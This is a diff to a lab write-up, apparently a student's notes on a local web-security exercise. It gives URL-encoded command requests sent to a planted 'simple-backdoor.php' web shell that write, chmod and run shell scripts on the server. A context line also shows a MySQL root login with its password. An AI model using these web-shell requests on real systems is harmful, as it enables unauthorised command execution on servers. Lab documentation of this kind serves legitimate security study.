@@ -173,7 +173,7 @@ mysql -u root -p1Tookie --database=mysql -e "SHOW TABLES"
 
 * use `echo` to create a script.sh file that has an arbitrary command in it
 
-## Encoding Breakdown
+`http://localhost:8090/simple-backdoor.php?cmd=echo+%22%23%21%2Fbin%2Fbash%0Awhoami%3E%2Fdev%2Fstdout%22+%3E+script.sh`
 
 | Character | Encoded As | Why |
 |-----------|------------|-----|
@@ -185,6 +185,29 @@ mysql -u root -p1Tookie --database=mysql -e "SHOW TABLES"
 | `\n` (newline) | `%0A` | Line break |
 | `>` | `%3E` | Angle bracket |
 
+* change script.sh to executable
 
-●   Change script.sh to executable
-●   Run your script.sh file
+`http://localhost:8090/simple-backdoor.php?cmd=chmod+%2Bx+script.sh`
+
+* run the script.sh file
+
+`http://localhost:8090/simple-backdoor.php?cmd=./script.sh`
+
+<img width="725" height="106" alt="image" src="https://github.com/user-attachments/assets/b2f9569c-c5b6-46f7-9556-9377fc2ee516" />
+
+* lets make it go to our html file
+
+`http://localhost:8090/simple-backdoor.php?cmd=echo+%22%23%21%2Fbin%2Fbash%0Acat+index.html+%7C+cat%22+%3E+%2Ftmp%2Fscript.sh`
+
+* make executable
+
+`http://localhost:8090/simple-backdoor.php?cmd=chmod+%2Bx+%2Ftmp%2Fscript.sh`
+
+* run new script
+
+`http://localhost:8090/simple-backdoor.php?cmd=%2Ftmp%2Fscript.sh`
+
+* wow!
+
+<img width="793" height="188" alt="image" src="https://github.com/user-attachments/assets/57584959-c360-4196-878f-d7a0cb1ebad6" />
+
